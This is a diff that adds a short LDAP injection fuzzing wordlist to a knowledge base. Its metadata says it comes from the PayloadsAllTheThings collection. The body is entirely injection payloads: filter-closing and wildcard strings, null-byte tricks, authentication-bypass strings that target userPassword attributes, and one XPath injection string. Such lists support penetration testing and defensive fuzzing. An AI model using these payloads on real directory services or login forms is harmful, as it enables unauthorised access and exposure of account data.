@@ -1,0 +1,30 @@
+---
+source: payloadsallthethings
+source_url: https://github.com/swisskyrepo/PayloadsAllTheThings
+source_path: LDAP Injection/Intruder/LDAP_FUZZ_SMALL.txt
+license: MIT License
+ingested_at: 2026-09-15
+vuln_class: ldap-injection
+node_type: kb
+---
+
+*
+*)(&
+*))%00
+)(cn=))\x00
+*()|%26'
+*()|&'
+*(|(mail=*))
+*(|(objectclass=*))
+*)(uid=*))(|(uid=*
+*/*
+*|
+/
+//
+//*
+@*
+|
+admin*
+admin*)((|userpassword=*)
+admin*)((|userPassword=*)
+x' or name()='username' or 'x'='ys
